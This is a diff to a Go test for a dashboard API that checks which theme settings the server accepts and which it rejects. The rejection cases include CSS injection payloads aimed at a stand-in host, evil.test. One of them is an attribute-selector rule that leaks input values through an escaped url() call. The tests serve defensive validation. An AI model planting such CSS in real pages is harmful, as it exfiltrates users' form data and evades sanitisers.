@@ -49,7 +49,8 @@ func TestDashboardsOnlyReachTheTeamsOwnDevices(t *testing.T) {
 	spec := dashboardSpec(map[string]any{
 		"light": map[string]any{"type": "DeviceControl", "props": map[string]any{"device": lamp.ID, "component": "light"}, "children": []any{}},
 	})
-	spec["theme"] = map[string]any{"preset": "midnight", "colors": map[string]any{"accent": "oklch(0.8 0.15 250)"}, "radius": 12}
+	spec["theme"] = map[string]any{"preset": "midnight", "colors": map[string]any{"accent": "oklch(0.8 0.15 250)"}, "radius": 12,
+		"css": `[data-type="Card"] > * { box-shadow: 0 0 24px var(--color-accent); content: "→" }`}
 	created := authed.PostJSON("/api/v1/dashboards", map[string]any{"name": "Living room", "spec": spec}).
 		AssertCreated().JSON[dashboardResp]().Dashboard
 	if created.Name != "Living room" || created.Version != 1 || created.Public {
@@ -75,6 +76,11 @@ func TestDashboardsOnlyReachTheTeamsOwnDevices(t *testing.T) {
 		"a theme that loads a URL": func() map[string]any {
 			s := dashboardSpec(map[string]any{})
 			s["theme"] = map[string]any{"colors": map[string]any{"canvas": "url(https://evil.test/x.png)"}}
+			return s
+		}(),
+		"theme CSS that loads a URL through an escape": func() map[string]any {
+			s := dashboardSpec(map[string]any{})
+			s["theme"] = map[string]any{"css": `input[value^="a"] { background: u\72l(https://evil.test/a) }`}
 			return s
 		}(),
 		"a device action in watch": dashboardSpec(map[string]any{
